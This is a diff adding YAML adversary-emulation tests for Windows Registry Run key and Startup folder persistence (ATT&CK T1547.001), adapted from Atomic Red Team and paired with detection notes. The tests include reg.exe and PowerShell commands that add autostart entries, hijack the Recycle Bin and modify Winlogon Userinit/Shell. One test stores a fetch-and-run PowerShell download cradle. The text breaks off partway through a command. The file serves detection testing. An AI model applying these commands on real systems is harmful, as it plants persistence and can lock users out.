@@ -1,0 +1,983 @@
+attack_technique: T1547.001
+display_name: 'Boot or Logon Autostart Execution: Registry Run Keys / Startup Folder'
+tactics:
+  - persistence
+  - privilege-escalation
+description: |
+  Adversaries make their programs start automatically when the system boots
+  or a user logs on, by adding them to registry autostart locations (the Run
+  and RunOnce keys, Winlogon values, policy Run keys and others) or by
+  placing files and shortcuts in Startup folders. Programs started this way
+  run with the privileges of the user who logs on, or as SYSTEM for some
+  boot-time locations.
+
+  It is one of the most common persistence methods because it is simple and
+  reliable, so attackers also use less-watched variants: redirecting the
+  Startup folder path, policy-based Run keys, Winlogon Userinit and Shell,
+  and boot-time values such as BootExecute.
+defenses:
+  - Monitoring autostart locations (Sysmon registry events, Autoruns baselines) and alerting on new entries pointing
+    at user-writable paths.
+  - Application control (WDAC or AppLocker) so programs placed in autostart locations cannot run.
+  - Limiting local administrator rights, which most machine-wide autostart locations need.
+tests:
+  - id: efc1ae6b-adbb-4598-a1fe-d7c52a486977
+    name: Run key value added for the current user (reg.exe)
+    description: Adds a value under HKCU\...\CurrentVersion\Run so a program starts at every logon of the current
+      user.
+    source:
+      type: art
+      art_guid: e55be3fd-3521-4610-9d1a-e210e42dcf05
+      art_name: Reg Key Run
+      changes: Value named SimTest; the runner records the Run value first and restores exactly what was there; the
+        exit code is the success check.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      command_to_execute:
+        description: Program the Run value starts.
+        type: path
+        default: C:\Path\SimTest.exe
+    registry:
+      - key: HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+        value: SimTest
+    execute:
+      shell: cmd
+      command: REG ADD "HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run" /V "SimTest" /t REG_SZ /F /D "#{command_to_execute}"
+    success_criteria: reg.exe writes the SimTest Run value and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: New Run values pointing at user-writable paths, written by reg.exe, scripts or Office processes; check
+        the target binary.
+      false_positives: Software installers and updaters add Run values routinely; baseline them.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 57f855c8-7153-45e8-9776-6274cf8f5ae0
+    name: RunOnceEx dependency added for all users
+    description: Adds a DLL dependency under HKLM\...\RunOnceEx\0001\Depend, which Windows loads once at the next
+      logon.
+    source:
+      type: art
+      art_guid: 554cbd88-cde1-4b56-8168-0be552eed9eb
+      art_name: Reg Key RunOnce
+      changes: Adds /f so reg.exe does not stop at an overwrite prompt; the runner records the value first and removes
+        the keys it created; the exit code is the success check.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      thing_to_execute:
+        description: DLL the RunOnceEx entry loads.
+        type: path
+        default: C:\Path\SimTest.dll
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnceEx\0001\Depend
+        value: '1'
+    execute:
+      shell: cmd
+      command: REG ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnceEx\0001\Depend /v 1 /d "#{thing_to_execute}"
+        /f
+    success_criteria: reg.exe writes the RunOnceEx dependency and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Any write under RunOnceEx outside Windows setup is rare; check the DLL path.
+      false_positives: Some enterprise installers.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 580eeed0-ae02-4cf9-b694-56fb08c48b06
+    name: RunOnce value that runs a PowerShell download cradle
+    description: |
+      Adds a NextRun value under HKLM RunOnce that starts powershell.exe with a download cradle at the next logon. Nothing is downloaded during the test; the URL is only stored in the value.
+    source:
+      type: art
+      art_guid: eb44f842-0457-4ddc-9b92-c4caa144ac42
+      art_name: PowerShell Registry RunOnce
+      changes: The key path is fixed so the runner can record and restore it (ART's reg_key_path input is dropped);
+        the stored URL is an input pinned to a fixed ART commit; success checks the value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      thing_to_execute:
+        description: Program the RunOnce value starts.
+        type: string
+        default: powershell.exe
+      url:
+        description: URL stored in the cradle (not contacted by the test).
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1547.001/src/Discovery.bat
+    registry:
+      - key: HKLM\Software\Microsoft\Windows\CurrentVersion\RunOnce
+        value: NextRun
+    execute:
+      shell: powershell
+      command: |
+        $RunOnceKey = "HKLM:\Software\Microsoft\Windows\CurrentVersion\RunOnce"
+        set-itemproperty $RunOnceKey "NextRun" '#{thing_to_execute} "IEX (New-Object Net.WebClient).DownloadString(`"#{url}`")"'
+        if (-not (Get-ItemProperty $RunOnceKey -Name NextRun -ErrorAction SilentlyContinue)) { Write-Error "NextRun was not written"; exit 1 }
+    success_criteria: The NextRun value with the cradle command exists under HKLM RunOnce.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Run or RunOnce values containing powershell with IEX, DownloadString or encoded commands are high fidelity.
+      false_positives: None expected for download cradles.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: be99500b-cce8-4c35-82cf-88131c819895
+    name: VBScript placed in the user and all-users Startup folders
+    description: Writes a harmless VBScript to both Startup folders and runs it with cscript, as malware does to persist
+      and start immediately.
+    source:
+      type: art
+      art_guid: 2cb98256-625e-4da9-9d44-f2e5f90b8bd5
+      art_name: Suspicious vbs file run from startup Folder
+      changes: ART's one-line script is written inline instead of copied from the ART folder; file names start with
+        simtest; success checks both copies ran; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        $user = "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest_vbsstartup.vbs"
+        $all = "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\simtest_vbsstartup.vbs"
+        Set-Content -Path $user -Value 'WScript.Echo("T1547.001 Hello, World VBS!")'
+        Set-Content -Path $all -Value 'WScript.Echo("T1547.001 Hello, World VBS!")'
+        $out = (cscript.exe //nologo $user) + (cscript.exe //nologo $all) | Out-String
+        Write-Output $out
+        if (([regex]::Matches($out, 'Hello, World VBS')).Count -lt 2) { Write-Error "the scripts did not run from the Startup folders"; exit 1 }
+    success_criteria: Both Startup folder copies exist and run, each printing the hello message.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest_vbsstartup.vbs" -ErrorAction SilentlyContinue
+        Remove-Item "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\simtest_vbsstartup.vbs" -ErrorAction SilentlyContinue
+      verify: |
+        if ((Test-Path "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest_vbsstartup.vbs") -or (Test-Path "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\simtest_vbsstartup.vbs")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Script files (.vbs, .js, .jse, .bat) created in Startup folders; check the creating process.
+      false_positives: Rare; legitimate software uses shortcuts, not scripts.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: ed1d4725-5fc4-43f1-960d-1e7464b7a850
+    name: Encoded JScript (.jse) placed in the user and all-users Startup folders
+    description: Writes a harmless JScript file with the .jse extension to both Startup folders and runs it with cscript
+      /E:Jscript.
+    source:
+      type: art
+      art_guid: dade9447-791e-4c8f-b04b-3a35855dfa06
+      art_name: Suspicious jse file run from startup Folder
+      changes: ART's one-line script is written inline instead of copied from the ART folder; file names start with
+        simtest; success checks both copies ran; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        $user = "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest_jsestartup.jse"
+        $all = "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\simtest_jsestartup.jse"
+        Set-Content -Path $user -Value 'WScript.Echo("T1547.001 Hello, World JSE!")'
+        Set-Content -Path $all -Value 'WScript.Echo("T1547.001 Hello, World JSE!")'
+        $out = (cscript.exe //nologo /E:Jscript $user) + (cscript.exe //nologo /E:Jscript $all) | Out-String
+        Write-Output $out
+        if (([regex]::Matches($out, 'Hello, World JSE')).Count -lt 2) { Write-Error "the scripts did not run from the Startup folders"; exit 1 }
+    success_criteria: Both Startup folder copies exist and run, each printing the hello message.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest_jsestartup.jse" -ErrorAction SilentlyContinue
+        Remove-Item "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\simtest_jsestartup.jse" -ErrorAction SilentlyContinue
+      verify: |
+        if ((Test-Path "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest_jsestartup.jse") -or (Test-Path "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\simtest_jsestartup.jse")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Script files created in Startup folders, especially .jse (encoded JScript); check the creating process.
+      false_positives: Rare.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 59309ce6-bcb8-406a-a43a-96eb1926a1f7
+    name: Batch file placed in the user and all-users Startup folders
+    description: Writes a harmless batch file to both Startup folders and starts both copies.
+    source:
+      type: art
+      art_guid: 5b6768e4-44d2-44f0-89da-a01d1430fd5e
+      art_name: Suspicious bat file run from startup Folder
+      changes: ART's one-line batch file is written inline; the copies are started hidden and waited for; file names
+        start with simtest; success checks both copies exist and started; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        $user = "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest_batstartup.bat"
+        $all = "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\simtest_batstartup.bat"
+        Set-Content -Path $user -Value 'echo " T1547.001 Hello World Bat"'
+        Set-Content -Path $all -Value 'echo " T1547.001 Hello World Bat"'
+        try {
+            Start-Process $user -Wait -WindowStyle Hidden -ErrorAction Stop
+            Start-Process $all -Wait -WindowStyle Hidden -ErrorAction Stop
+        } catch { Write-Error $_; exit 1 }
+    success_criteria: Both batch files are written to the Startup folders and start without error.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest_batstartup.bat" -ErrorAction SilentlyContinue
+        Remove-Item "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\simtest_batstartup.bat" -ErrorAction SilentlyContinue
+      verify: |
+        if ((Test-Path "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup\simtest_batstartup.bat") -or (Test-Path "C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp\simtest_batstartup.bat")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Batch files created in Startup folders by scripts or downloads.
+      false_positives: Rare; some admins drop login scripts there.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: c2d88484-4cc1-480e-80a6-e234ed27afeb
+    name: Shortcut to an executable placed in the user Startup folder
+    description: Creates a .lnk shortcut to calc.exe in the current user's Startup folder through the WScript.Shell
+      COM object.
+    source:
+      type: art
+      art_guid: 24e55612-85f6-4bd6-ae74-a73d02e3441d
+      art_name: Add Executable Shortcut Link to User Startup Folder
+      changes: Runs without admin rights, which it does not need; shortcut named simtest_calc.lnk; success and cleanup
+        are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        $Target = "C:\Windows\System32\calc.exe"
+        $ShortcutLocation = "$home\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\simtest_calc.lnk"
+        $WScriptShell = New-Object -ComObject WScript.Shell
+        $Create = $WScriptShell.CreateShortcut($ShortcutLocation)
+        $Create.TargetPath = $Target
+        $Create.Save()
+        if (-not (Test-Path $ShortcutLocation)) { Write-Error "the shortcut was not created"; exit 1 }
+    success_criteria: simtest_calc.lnk exists in the user's Startup folder and points at calc.exe.
+    cleanup:
+      shell: powershell
+      command: Remove-Item "$home\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\simtest_calc.lnk"
+        -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$home\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\simtest_calc.lnk")
+        { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: New .lnk files in Startup folders whose target is outside Program Files, or that run scripts or LOLBins.
+      false_positives: Applications that add their own Startup shortcuts.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 380bcb26-c2db-4cba-80c9-c7a4ec6e6ec9
+    name: Recycle Bin open command hijacked
+    description: Sets the open command of the Recycle Bin's COM class to calc.exe, so opening the Recycle Bin runs
+      the payload.
+    source:
+      type: art
+      art_guid: bda6a3d6-7aa7-4e89-908b-306772e9662f
+      art_name: Add persistance via Recycle bin
+      changes: Marked as needing admin (it writes the machine-wide class registration); the runner records the value
+        and removes only the keys the test created (ART deletes the whole shell\open key); the exit code is the success
+        check.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKCR\CLSID\{645FF040-5081-101B-9F08-00AA002F954E}\shell\open\command
+        value: ''
+    execute:
+      shell: cmd
+      command: reg ADD "HKCR\CLSID\{645FF040-5081-101B-9F08-00AA002F954E}\shell\open\command" /ve /d "calc.exe" /f
+    success_criteria: reg.exe writes the Recycle Bin open command and exits 0.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Writes to shell\open\command under the Recycle Bin CLSID {645FF040-...}; nothing legitimate does this.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 30eab893-c33c-44d8-bf4d-efca8e4c721e
+    name: SystemBC-style hidden PowerShell Run value
+    description: Adds a Run value named socks5_powershell that starts a hidden PowerShell with execution policy bypass,
+      as SystemBC does.
+    source:
+      type: art
+      art_guid: 9dc7767b-30c1-4cc4-b999-50cab5e27891
+      art_name: SystemBC Malware-as-a-Service Registry
+      changes: The key path is fixed so the runner can record and restore it (ART's reg_key_path input is dropped);
+        success checks the value.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      reg_key_value:
+        description: Command stored in the Run value.
+        type: string
+        default: powershell.exe -windowstyle hidden -ExecutionPolicy Bypass -File
+    registry:
+      - key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+        value: socks5_powershell
+    execute:
+      shell: powershell
+      command: |
+        $RunKey = "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"
+        Set-ItemProperty -Path $RunKey -Name "socks5_powershell" -Value "#{reg_key_value}"
+        if (-not (Get-ItemProperty $RunKey -Name socks5_powershell -ErrorAction SilentlyContinue)) { Write-Error "the Run value was not written"; exit 1 }
+    success_criteria: The socks5_powershell Run value exists.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Run values that start powershell.exe with -windowstyle hidden or -ExecutionPolicy Bypass.
+      false_positives: Rare.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 71249b41-8aba-456d-831c-50641d424d59
+    name: All-users Startup folder redirected (HKLM User Shell Folders)
+    description: |
+      Points the machine-wide "Common Startup" shell folder at a new folder that holds a copy of calc.exe, so everything placed there starts at every user's logon. Windows Explorer reads the redirected path at the next logon.
+    source:
+      type: art
+      art_guid: acfef903-7662-447e-a391-9c91c2f00f7b
+      art_name: Change Startup Folder - HKLM Modify User Shell Folders Common Startup Value
+      changes: The runner restores the exact previous value, including its REG_EXPAND_SZ type (ART writes a fixed
+        default); folder renamed to start with simtest; success checks the value; cleanup of the folder is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      new_startup_folder:
+        description: Folder the Startup path is redirected to.
+        type: path
+        default: $env:TMP\simtest-startup-all\
+      payload:
+        description: Program copied into the new folder.
+        type: path
+        default: C:\Windows\System32\calc.exe
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders
+        value: Common Startup
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Path "#{new_startup_folder}" -Force | Out-Null
+        Copy-Item -Path "#{payload}" -Destination "#{new_startup_folder}"
+        Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders" -Name "Common Startup" -Value "#{new_startup_folder}"
+        if ((Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders").'Common Startup' -ne "#{new_startup_folder}") { Write-Error "Common Startup was not redirected"; exit 1 }
+    success_criteria: Common Startup points at the new folder, which contains the payload copy.
+    cleanup:
+      shell: powershell
+      command: Remove-Item "#{new_startup_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{new_startup_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Changes to Startup or Common Startup under User Shell Folders are rare and high fidelity; inspect the
+        new folder.
+      false_positives: Folder redirection set by Group Policy.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 86c65abc-dab8-4763-90c3-9c0c77222032
+    name: User Startup folder redirected (HKCU User Shell Folders)
+    description: |
+      Points the current user's Startup shell folder at a new folder that holds a copy of calc.exe, so everything placed there starts at the user's next logon.
+    source:
+      type: art
+      art_guid: 8834b65a-f808-4ece-ad7e-2acdf647aafa
+      art_name: Change Startup Folder - HKCU Modify User Shell Folders Startup Value
+      changes: The runner restores the exact previous value, including its REG_EXPAND_SZ type (ART writes an expanded
+        path); folder renamed to start with simtest; success checks the value; cleanup of the folder is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      new_startup_folder:
+        description: Folder the Startup path is redirected to.
+        type: path
+        default: $env:TMP\simtest-startup-user\
+      payload:
+        description: Program copied into the new folder.
+        type: path
+        default: C:\Windows\System32\calc.exe
+    registry:
+      - key: HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders
+        value: Startup
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Path "#{new_startup_folder}" -Force | Out-Null
+        Copy-Item -Path "#{payload}" -Destination "#{new_startup_folder}"
+        Set-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders" -Name "Startup" -Value "#{new_startup_folder}"
+        if ((Get-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Folders").Startup -ne "#{new_startup_folder}") { Write-Error "Startup was not redirected"; exit 1 }
+    success_criteria: The user's Startup folder points at the new folder, which contains the payload copy.
+    cleanup:
+      shell: powershell
+      command: Remove-Item "#{new_startup_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{new_startup_folder}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Changes to the Startup value under User Shell Folders written by anything other than Explorer or Group
+        Policy.
+      false_positives: Folder redirection and profile management tools.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 43e8ca8c-6de1-4384-8bda-6ae1da242db3
+    name: Policy-based Run key value for the current user (Policies\Explorer\Run)
+    description: Adds a value under HKCU\...\Policies\Explorer\Run, a less-watched autostart location honoured by
+      Explorer at logon.
+    source:
+      type: art
+      art_guid: a70faea1-e206-4f6f-8d9a-67379be8f6f1
+      art_name: HKCU - Policy Settings Explorer Run Key
+      changes: Runs without admin rights, which HKCU does not need; value named simtest; the runner records the value
+        and removes the keys it created; success checks the value.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      target_key_value_name:
+        description: Name of the Run value.
+        type: string
+        default: simtest
+      payload:
+        description: Program the value starts.
+        type: path
+        default: C:\Windows\System32\calc.exe
+    registry:
+      - key: HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run
+        value: '#{target_key_value_name}'
+    execute:
+      shell: powershell
+      command: |
+        if (!(Test-Path -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer")) { New-Item -ItemType Key -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer" | Out-Null }
+        if (!(Test-Path -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run")) { New-Item -ItemType Key -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run" | Out-Null }
+        Set-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run" -Name "#{target_key_value_name}" -Value "#{payload}"
+        if (-not (Get-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run" -Name "#{target_key_value_name}" -ErrorAction SilentlyContinue)) { Write-Error "the value was not written"; exit 1 }
+    success_criteria: The value exists under HKCU Policies\Explorer\Run.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Any value under Policies\Explorer\Run that Group Policy did not set is suspicious.
+      false_positives: Rare; set through Group Policy in a few enterprises.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 2dde37e8-68a0-474e-887c-f28e029cdc31
+    name: Policy-based Run key value for all users (Policies\Explorer\Run)
+    description: Adds a value under HKLM\...\Policies\Explorer\Run, which starts a program at every user's logon.
+    source:
+      type: art
+      art_guid: b5c9a9bc-dda3-4ea0-b16a-add8e81ab75f
+      art_name: HKLM - Policy Settings Explorer Run Key
+      changes: Value named simtest; the runner records the value and removes the keys it created; success checks the
+        value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      target_key_value_name:
+        description: Name of the Run value.
+        type: string
+        default: simtest
+      payload:
+        description: Program the value starts.
+        type: path
+        default: C:\Windows\System32\calc.exe
+    registry:
+      - key: HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run
+        value: '#{target_key_value_name}'
+    execute:
+      shell: powershell
+      command: |
+        if (!(Test-Path -Path "HKLM:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run")) { New-Item -ItemType Key -Path "HKLM:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run" | Out-Null }
+        Set-ItemProperty -Path "HKLM:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run" -Name "#{target_key_value_name}" -Value "#{payload}"
+        if (-not (Get-ItemProperty "HKLM:\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run" -Name "#{target_key_value_name}" -ErrorAction SilentlyContinue)) { Write-Error "the value was not written"; exit 1 }
+    success_criteria: The value exists under HKLM Policies\Explorer\Run.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry value"
+    analyst_notes:
+      triage: Any value under HKLM Policies\Explorer\Run that Group Policy did not set is suspicious.
+      false_positives: Rare.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 5bcc8336-ba92-43ef-8ecf-190bb6e836b5
+    name: Program appended to Winlogon Userinit
+    description: |
+      Appends a program to the Winlogon Userinit value, which runs at every logon alongside userinit.exe. A broken Userinit value can stop users logging on, so the runner restores the exact original value; run only on lab hosts.
+    source:
+      type: art
+      art_guid: f7fab6cc-8ece-4ca7-a0f1-30a22fccd374
+      art_name: HKLM - Append Command to Winlogon Userinit KEY Value
+      changes: The runner records Userinit (and the Userinit-backup value the test creates) and restores them exactly,
+        instead of relying on the test's own backup value; success checks the payload was appended.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload:
+        description: Program appended to Userinit.
+        type: path
+        default: C:\Windows\System32\calc.exe
+    registry:
+      - key: HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: Userinit
+      - key: HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: Userinit-backup
+    execute:
+      shell: powershell
+      command: |
+        $oldvalue = $(Get-ItemPropertyValue -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name "Userinit");
+        Set-ItemProperty -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name "Userinit-backup" -Value "$oldvalue";
+        $newvalue = $oldvalue + " #{payload}";
+        Set-ItemProperty -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name "Userinit" -Value "$newvalue"
+        if ((Get-ItemPropertyValue -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name "Userinit") -notlike "*#{payload}") { Write-Error "Userinit was not changed"; exit 1 }
+    success_criteria: Userinit ends with the payload path.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Any change to Winlogon Userinit away from C:\Windows\system32\userinit.exe, is a high-fidelity persistence
+        signal.
+      false_positives: Very rare; a few legacy agents.
+    references:
+      - https://attack.mitre.org/techniques/T1547/001/
+      - https://attack.mitre.org/techniques/T1547/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1547.001/T1547.001.yaml
+
+  - id: 0976b4ed-a43d-4cd0-8b0d-6cfbadd8f2a3
+    name: Program appended to the Winlogon Shell value
+    description: |
+      Appends a second program to the Winlogon Shell value (normally explorer.exe), which then starts at every logon. A broken Shell value can leave users without a desktop, so the runner restores the exact original value; run only on lab hosts.
+    source:
+      type: art
+      art_guid: 1d958c61-09c6-4d9e-b26b-4130314e520e
+      art_name: 'HKLM - Modify default System Shell - Winlogon Shell KEY Value '
+      changes: The runner records Shell (and the Shell-backup value the test creates) and restores them exactly; success
+        checks the payload was appended.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload:
+        description: Program appended to the Shell value.
+        type: path
+        default: C:\Windows\explorer.exe
+    registry:
+      - key: HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: Shell
+      - key: HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: Shell-backup
+    execute:
+      shell: powershell
+      command: |
+        $oldvalue = $(Get-ItemPropertyValue -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name "Shell");
+        Set-ItemProperty -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" -Name "Shell-backup" -Value "$oldvalue";
+        $newvalue = $oldvalue + ", #{payload}";
